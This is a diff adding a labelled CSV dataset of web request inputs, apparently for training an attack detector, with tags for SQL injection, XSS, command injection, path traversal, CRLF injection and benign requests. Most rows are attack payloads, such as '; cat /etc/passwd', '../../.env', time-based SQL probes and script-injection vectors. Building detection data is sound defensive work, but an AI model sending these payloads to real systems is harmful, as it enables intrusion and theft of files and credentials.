@@ -1,0 +1,58 @@
+text,label,category
+' having 1=1 -- /courses get,1,sqli
+$(whoami) /api/logout post,1,command_injection
+15 /api/comments get,0,normal
+../../.env /search post,1,path_traversal
+; cat /etc/passwd /users/105 get,1,command_injection
+' or 1=1 /api/users get,1,sqli
+"<a href=""javascript:confirm(1)"">open</a> /api/notifications get",1,xss
+..\..\windows\win.ini /cart/add post,1,path_traversal
+<script>alert(document.domain)</script> /api/cart/items/101 delete,1,xss
+`date` /api/orders post,1,command_injection
+1 and 1=2 /orders get,1,sqli
+"' and benchmark(5000000,md5(1)) -- /api/profile post",1,sqli
+|| whoami /images get,1,command_injection
+<script src=https://example.invalid/xss.js></script> /account get,1,xss
+"' and ascii(substring(database(),1,1))>64 -- /images get",1,sqli
+/api/wishlist/items/205 delete,0,normal
+""" or 1=1 -- /about get",1,sqli
+<svg onload=alert(1)> /api/reviews get,1,xss
+"/
+set-cookie:crlf=injection /products get",1,crlf
+"/?set-cookie:crlf=injection /search get",1,crlf
+"/x-test:injected /search post",1,crlf
+<input onfocus=alert(1) autofocus> /products get,1,xss
+/api/users/105 patch,0,normal
+; id -u /api/profile put,1,command_injection
+/login get,0,normal
+/contact post,0,normal
+1 and sleep(5) /api/register post,1,sqli
+"/
+set-cookie:session=test /settings get",1,crlf
+/users/105 get,0,normal
+completed /orders get,0,normal
+<img src=x onerror=alert(1)> /api/products post,1,xss
+overview /profile get,0,normal
+"/
+x-test:injected /login post",1,crlf
+/api/users/105 put,0,normal
+/api/subscribe post,0,normal
+../../../etc/group /api/products post,1,path_traversal
+/register post,0,normal
+' union all select null-- /api/notifications get,1,sqli
+127.0.0.1; whoami /orders get,1,command_injection
+' or '1'='1 / get,1,sqli
+/api/cart/items/105 delete,0,normal
+"/../
+set-cookie:crlf=injection /products get",1,crlf
+; whoami /api/users get,1,command_injection
+' or sleep(5) -- /api/login post,1,sqli
+$(whoami) /api/comments get,1,command_injection
+development /employees get,0,normal
+<video autoplay oncanplay=alert(1)> /students get,1,xss
+../../../../boot.ini /login post,1,path_traversal
+/api/profile patch,0,normal
+' or 1=1 /* /search get,1,sqli
+`whoami` /api/users/102 put,1,command_injection
+; ls -la /api/feedback post,1,command_injection
+2026-12-08 /api/bookings get,0,normal
